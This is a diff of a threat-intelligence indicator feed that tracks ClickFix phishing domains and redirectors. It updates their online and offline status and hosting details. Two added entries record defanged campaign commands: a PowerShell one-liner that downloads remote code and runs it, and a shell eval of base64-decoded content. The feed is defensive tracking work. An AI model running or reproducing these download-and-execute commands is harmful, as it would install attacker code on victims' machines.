@@ -319436,7 +319554,7 @@
    "hosts": [
     {
      "host": "vtb-kleve.de",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-31"
     }
@@ -320075,11 +320193,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-31",
    "last_online": "2026-12-02",
-   "offline_since": null,
+   "offline_since": "2026-12-02",
    "url": "https://waldfriedhof-fuer-tiere.de/",
    "brand": null,
    "product": null,
@@ -320108,7 +320226,7 @@
    "hosts": [
     {
      "host": "waldfriedhof-fuer-tiere.de",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-31"
     }
@@ -322740,11 +322858,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-31",
    "last_online": "2026-12-02",
-   "offline_since": null,
+   "offline_since": "2026-12-02",
    "url": "https://wer-design.de/",
    "brand": null,
    "product": null,
@@ -322773,7 +322891,7 @@
    "hosts": [
     {
      "host": "wer-design.de",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-31"
     }
@@ -323406,6 +323524,54 @@
    ]
   },
   {
+   "indicator": "whataresteroids.com",
+   "type": "domain",
+   "category": "clickfix",
+   "backend_for": null,
+   "campaign": null,
+   "role": "Phishing page",
+   "status": "online",
+   "first_seen": "2026-12-02",
+   "last_seen": "2026-12-02",
+   "last_online": "2026-12-02",
+   "offline_since": null,
+   "url": "https://whataresteroids.com/",
+   "brand": null,
+   "product": null,
+   "hosting": "Cloudflare (proxied)",
+   "dns": "Cloudflare",
+   "ip": "188.114.96.3",
+   "asn": "AS13335",
+   "org": "CLOUDFLARENET - Cloudflare, Inc., US",
+   "country": null,
+   "ips": [
+    {
+     "ip": "188.114.96.3",
+     "asn": "AS13335",
+     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
+     "first_seen": "2026-12-02",
+     "last_seen": "2026-12-02"
+    }
+   ],
+   "hosts": [
+    {
+     "host": "whataresteroids.com",
+     "status": "online",
+     "first_seen": "2026-12-02",
+     "last_seen": "2026-12-02"
+    }
+   ],
+   "actor": null,
+   "actor_link": null,
+   "commands": [
+    "irm 'browse-gh-codes[.]beer/[id]'|iex"
+   ],
+   "connects_to": [
+    "browse-gh-codes.beer"
+   ],
+   "lure_from": []
+  },
+  {
    "indicator": "whatiskick.com",
    "type": "domain",
    "category": "clickfix",
@@ -323773,6 +323939,56 @@
     "browse-cloud.codes",
     "img-codes-cloude.info"
    ]
+  },
+  {
+   "indicator": "whitedoorstudio.com",
+   "type": "domain",
+   "category": "clickfix",
+   "backend_for": null,
+   "campaign": null,
+   "role": "Phishing page",
+   "status": "online",
+   "first_seen": "2026-12-02",
+   "last_seen": "2026-12-02",
+   "last_online": "2026-12-02",
+   "offline_since": null,
+   "url": "https://whitedoorstudio.com/",
+   "brand": null,
+   "product": null,
+   "hosting": "SASG SaSG GmbH & Co. KG",
+   "dns": "ltdns.eu",
+   "ip": "95.142.78.113",
+   "asn": "AS51483",
+   "org": "SASG SaSG GmbH & Co. KG, DE",
+   "country": "DE",
+   "ips": [
+    {
+     "ip": "95.142.78.113",
+     "asn": "AS51483",
+     "org": "SASG SaSG GmbH & Co. KG, DE",
+     "first_seen": "2026-12-02",
+     "last_seen": "2026-12-02"
+    }
+   ],
+   "hosts": [
+    {
+     "host": "whitedoorstudio.com",
+     "status": "online",
+     "first_seen": "2026-12-02",
+     "last_seen": "2026-12-02"
+    }
+   ],
+   "actor": null,
+   "actor_link": null,
+   "commands": [
+    "irm 'browse-gh-codes[.]beer/[id]'|iex",
+    "# Check Code: [id] _cb37=[id];eval \"$(printf '%s' '[encoded]'|base64 -d)\""
+   ],
+   "connects_to": [
+    "browse-gh-codes.beer",
+    "policysync.pro"
+   ],
+   "lure_from": []
   },
   {
    "indicator": "whitekyikyi.com",
@@ -324282,10 +324498,10 @@
     "interseq.at",
     "nikogdatakonebilo.cc",
     "yellow-monkey.cfd",
+    "newhurodl.org",
     "efreitorher.org",
     "biboiboboorl.org",
     "barabulkaaaa.org",
-    "newhurodl.org",
     "yaebalciganovvjopu.org",
     "pizdalisibivet.org",
     "yaponovosh.org"
@@ -324587,11 +324803,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-31",
    "last_online": "2026-12-02",
-   "offline_since": null,
+   "offline_since": "2026-12-02",
    "url": "https://winkelgrund.de/",
    "brand": null,
    "product": null,
@@ -324620,7 +324836,7 @@
    "hosts": [
     {
      "host": "winkelgrund.de",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-31"
     }
@@ -326715,7 +326931,7 @@
      "asn": "AS22612",
      "org": "NAMECHEAP-NET - Namecheap, Inc., US",
      "first_seen": "2026-10-23",
-     "last_seen": "2026-12-01"
+     "last_seen": "2026-12-02"
     }
    ],
    "hosts": [
@@ -326723,7 +326939,7 @@
      "host": "x666gamee.com.pk",
      "status": "online",
      "first_seen": "2026-10-23",
-     "last_seen": "2026-12-01"
+     "last_seen": "2026-12-02"
     }
    ],
    "actor": null,
@@ -328732,11 +328948,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-30",
    "last_online": "2026-12-02",
-   "offline_since": null,
+   "offline_since": "2026-12-02",
    "url": "https://xn--coc-ingolstadt-sd-i3b.de/",
    "brand": null,
    "product": null,
@@ -328765,7 +328981,7 @@
    "hosts": [
     {
      "host": "xn--coc-ingolstadt-sd-i3b.de",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-30"
     }
@@ -328981,11 +329197,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-21",
    "last_seen": "2026-10-21",
-   "last_online": "2026-10-24",
-   "offline_since": "2026-10-24",
+   "last_online": "2026-12-02",
+   "offline_since": null,
    "url": "https://www.xn--tmrermesterhenrikkrygernielsen-lbd.dk/",
    "brand": null,
    "product": null,
@@ -329007,7 +329223,7 @@
    "hosts": [
     {
      "host": "www.xn--tmrermesterhenrikkrygernielsen-lbd.dk",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-21",
      "last_seen": "2026-10-21"
     }
@@ -336194,11 +336410,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-10-30",
    "last_seen": "2026-10-31",
    "last_online": "2026-12-02",
-   "offline_since": null,
+   "offline_since": "2026-12-02",
    "url": "https://zoek-je-hovenier.nl/nl/",
    "brand": null,
    "product": null,
@@ -336227,7 +336443,7 @@
    "hosts": [
     {
      "host": "zoek-je-hovenier.nl",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-10-30",
      "last_seen": "2026-10-31"
     }
